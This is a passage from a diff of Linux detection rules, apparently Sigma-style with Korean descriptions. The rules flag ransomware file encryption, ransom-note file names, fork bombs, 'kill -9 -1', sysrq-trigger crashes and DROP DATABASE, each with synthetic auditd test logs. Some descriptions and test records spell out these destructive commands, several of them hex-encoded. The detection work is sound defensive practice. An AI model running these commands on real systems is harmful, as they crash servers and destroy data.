+          type=SYSCALL msg=audit(1764706798.114:8114): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8114 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706798.114:8114): cwd="/root"
+          type=PATH msg=audit(1764706798.114:8114): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706798.114:8114): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706798.114:8114): item=2 name="/srv/share/.tmp8114" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706798.114:8114): item=3 name="/srv/share/doc16.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706798.114:8114):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706805.115:8115): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8115 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706805.115:8115): cwd="/root"
+          type=PATH msg=audit(1764706805.115:8115): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706805.115:8115): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706805.115:8115): item=2 name="/srv/share/.tmp8115" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706805.115:8115): item=3 name="/srv/share/doc17.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706805.115:8115):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706812.116:8116): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8116 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706812.116:8116): cwd="/root"
+          type=PATH msg=audit(1764706812.116:8116): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706812.116:8116): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706812.116:8116): item=2 name="/srv/share/.tmp8116" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706812.116:8116): item=3 name="/srv/share/doc18.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706812.116:8116):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706819.117:8117): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8117 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706819.117:8117): cwd="/root"
+          type=PATH msg=audit(1764706819.117:8117): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706819.117:8117): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706819.117:8117): item=2 name="/srv/share/.tmp8117" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706819.117:8117): item=3 name="/srv/share/doc19.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706819.117:8117):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706826.118:8118): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8118 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706826.118:8118): cwd="/root"
+          type=PATH msg=audit(1764706826.118:8118): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706826.118:8118): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706826.118:8118): item=2 name="/srv/share/.tmp8118" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706826.118:8118): item=3 name="/srv/share/doc20.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706826.118:8118):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706833.119:8119): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8119 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706833.119:8119): cwd="/root"
+          type=PATH msg=audit(1764706833.119:8119): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706833.119:8119): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706833.119:8119): item=2 name="/srv/share/.tmp8119" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706833.119:8119): item=3 name="/srv/share/doc21.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706833.119:8119):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706861.123:8123): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8123 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cp" exe="/usr/bin/cp" key="watch"
+        type=CWD msg=audit(1764706861.123:8123): cwd="/root"
+        type=PATH msg=audit(1764706861.123:8123): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706861.123:8123): item=1 name="/srv/share/doc1.xlsx" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706861.123:8123):
+    nomatch_sequence:
+    - - audit: |-
+          type=SYSCALL msg=audit(1764706840.120:8120): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8120 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="watch"
+          type=CWD msg=audit(1764706840.120:8120): cwd="/root"
+          type=PATH msg=audit(1764706840.120:8120): item=0 name="/backup/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706840.120:8120): item=1 name="/backup/db0.sql.gz.enc" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706840.120:8120):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706847.121:8121): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8121 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="watch"
+          type=CWD msg=audit(1764706847.121:8121): cwd="/root"
+          type=PATH msg=audit(1764706847.121:8121): item=0 name="/backup/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706847.121:8121): item=1 name="/backup/db1.sql.gz.enc" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706847.121:8121):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706854.122:8122): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8122 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="watch"
+          type=CWD msg=audit(1764706854.122:8122): cwd="/root"
+          type=PATH msg=audit(1764706854.122:8122): item=0 name="/backup/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706854.122:8122): item=1 name="/backup/db2.sql.gz.enc" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706854.122:8122):
+- key: lnx-ransom-note-write
+  title: 랜섬웨어 협박 안내문 파일 생성
+  description: HOW_TO_DECRYPT, README_FOR_DECRYPT 처럼 랜섬웨어 협박 안내문에 흔한 이름의 파일이 생겼다.
+  level: high
+  tags: [attack.impact, attack.t1486]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|contains: [how_to_decrypt, how-to-decrypt, readme_for_decrypt, decrypt_instructions, restore_my_files, recover_files, how_to_recover, _readme_decrypt, readme-warning,
+        '!!!read_me']
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706868.124:8124): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8124 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+        type=CWD msg=audit(1764706868.124:8124): cwd="/root"
+        type=PATH msg=audit(1764706868.124:8124): item=0 name="/var/www/html/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706868.124:8124): item=1 name="/var/www/html/HOW_TO_DECRYPT.txt" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706868.124:8124):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706875.125:8125): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8125 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+        type=CWD msg=audit(1764706875.125:8125): cwd="/root"
+        type=PATH msg=audit(1764706875.125:8125): item=0 name="/home/alice/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706875.125:8125): item=1 name="/home/alice/README_FOR_DECRYPT.html" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706875.125:8125):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706882.126:8126): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8126 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="git" exe="/usr/bin/git" key="watch"
+        type=CWD msg=audit(1764706882.126:8126): cwd="/root"
+        type=PATH msg=audit(1764706882.126:8126): item=0 name="/var/www/html/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706882.126:8126): item=1 name="/var/www/html/README.md" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706882.126:8126):
+- key: lnx-fork-bomb
+  title: 포크 폭탄 실행 (자기 복제로 서버 마비)
+  description: ''':(){ :|:& }'' 처럼 자기 자신을 끝없이 복제하는 함수(포크 폭탄)가 실행됐다. 프로세스 수를 폭증시켜 서버를 멈추게 만드는 서비스 거부 공격이다.'
+  level: high
+  tags: [attack.impact, attack.t1499.001]
+  detection:
+    sel: {CommandLine|re: '(?<!\w)(\w{1,64}|:)\s*\(\)\s*\{\s*\1\s*\|\s*\1\s*&'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706889.127:8127): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8127 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706889.127:8127): argc=3 a0="bash" a1="-c" a2=3A28297B203A7C3A26207D
+        type=CWD msg=audit(1764706889.127:8127): cwd="/root"
+        type=PATH msg=audit(1764706889.127:8127): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706889.127:8127):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706896.128:8128): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8128 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706896.128:8128): argc=3 a0="bash" a1="-c" a2=6228297B20627C6226207D
+        type=CWD msg=audit(1764706896.128:8128): cwd="/root"
+        type=PATH msg=audit(1764706896.128:8128): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706896.128:8128):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706903.129:8129): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8129 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706903.129:8129): argc=3 a0="bash" a1="-c" a2=6628297B206563686F2068693B207D3B2066
+        type=CWD msg=audit(1764706903.129:8129): cwd="/root"
+        type=PATH msg=audit(1764706903.129:8129): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706903.129:8129):
+- key: lnx-kill-all-processes
+  title: 모든 프로세스 강제 종료 (kill -9 -1)
+  description: kill -9 -1 로 실행 권한이 닿는 모든 프로세스를 한꺼번에 죽였다. 서비스를 마비시키거나, 랜섬웨어가 파일을 잠그기 전에 쓰는 행동이다.
+  level: high
+  tags: [attack.impact, attack.t1489]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:kill)(?=\s|$)\s+(?:-9|-KILL|-SIGKILL|-s\s+(?:9|KILL))\s+-1(?:\s|$)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706910.130:8130): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8130 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kill" exe="/usr/bin/kill" key="exec"
+        type=EXECVE msg=audit(1764706910.130:8130): argc=3 a0="kill" a1="-9" a2="-1"
+        type=CWD msg=audit(1764706910.130:8130): cwd="/root"
+        type=PATH msg=audit(1764706910.130:8130): item=0 name="/usr/bin/kill" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706910.130:8130):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706917.131:8131): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8131 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kill" exe="/usr/bin/kill" key="exec"
+        type=EXECVE msg=audit(1764706917.131:8131): argc=3 a0="kill" a1="-9" a2="4123"
+        type=CWD msg=audit(1764706917.131:8131): cwd="/root"
+        type=PATH msg=audit(1764706917.131:8131): item=0 name="/usr/bin/kill" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706917.131:8131):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706924.132:8132): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8132 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kill" exe="/usr/bin/kill" key="exec"
+        type=EXECVE msg=audit(1764706924.132:8132): argc=3 a0="kill" a1="-HUP" a2="1"
+        type=CWD msg=audit(1764706924.132:8132): cwd="/root"
+        type=PATH msg=audit(1764706924.132:8132): item=0 name="/usr/bin/kill" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706924.132:8132):
+- key: lnx-sysrq-trigger-crash
+  title: 커널 강제 재부팅·충돌 명령 (sysrq-trigger)
+  description: /proc/sysrq-trigger 에 c(충돌)·b(즉시 재부팅)·o(즉시 종료)를 써서 서버를 갑자기 멈췄다. 디스크 정리 없이 꺼지므로 데이터가 손상될 수 있다.
+  level: high
+  tags: [attack.impact, attack.t1529]
+  detection:
+    sel: {CommandLine|re: 'echo\s+[cbo]\s*>\s*/proc/sysrq-trigger'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706931.133:8133): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8133 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706931.133:8133): argc=3 a0="sh" a1="-c" a2=6563686F2063203E202F70726F632F73797372712D74726967676572
+        type=CWD msg=audit(1764706931.133:8133): cwd="/root"
+        type=PATH msg=audit(1764706931.133:8133): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706931.133:8133):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706938.134:8134): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8134 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706938.134:8134): argc=3 a0="sh" a1="-c" a2=6563686F2062203E2F70726F632F73797372712D74726967676572
+        type=CWD msg=audit(1764706938.134:8134): cwd="/root"
+        type=PATH msg=audit(1764706938.134:8134): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706938.134:8134):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706945.135:8135): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8135 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706945.135:8135): argc=3 a0="sh" a1="-c" a2=6563686F2077203E202F70726F632F73797372712D74726967676572
+        type=CWD msg=audit(1764706945.135:8135): cwd="/root"
+        type=PATH msg=audit(1764706945.135:8135): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706945.135:8135):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706952.136:8136): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8136 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cat" exe="/usr/bin/cat" key="exec"
+        type=EXECVE msg=audit(1764706952.136:8136): argc=2 a0="cat" a1="/proc/sys/kernel/sysrq"
+        type=CWD msg=audit(1764706952.136:8136): cwd="/root"
+        type=PATH msg=audit(1764706952.136:8136): item=0 name="/usr/bin/cat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706952.136:8136):
+- key: lnx-mysql-drop-database-cli
+  title: 명령줄에서 데이터베이스 통째 삭제 (DROP DATABASE)
+  description: mysql/psql 명령줄로 DROP DATABASE 를 실행했다. 데이터 파괴 또는 '데이터를 지웠으니 돈을 내라'는 협박형 공격에서 보인다.
+  level: medium
+  tags: [attack.impact, attack.t1485]
+  falsepositives: [개발 서버의 시험 DB 정리]
+  detection:
+    sel:
+      CommandLine|contains: [mysql, mariadb, psql]
+    sel_d: {CommandLine|re: '(?i)drop\s+(?:database|schema)'}
+    condition: sel and sel_d
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706959.137:8137): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8137 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="mysql" exe="/usr/bin/mysql" key="exec"
+        type=EXECVE msg=audit(1764706959.137:8137): argc=3 a0="mysql" a1="-e" a2=44524F502044415441424153452073686F70
+        type=CWD msg=audit(1764706959.137:8137): cwd="/root"
+        type=PATH msg=audit(1764706959.137:8137): item=0 name="/usr/bin/mysql" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706959.137:8137):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706966.138:8138): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8138 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="mysql" exe="/usr/bin/mysql" key="exec"
+        type=EXECVE msg=audit(1764706966.138:8138): argc=3 a0="mysql" a1="-e" a2=53484F5720444154414241534553
+        type=CWD msg=audit(1764706966.138:8138): cwd="/root"
+        type=PATH msg=audit(1764706966.138:8138): item=0 name="/usr/bin/mysql" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706966.138:8138):
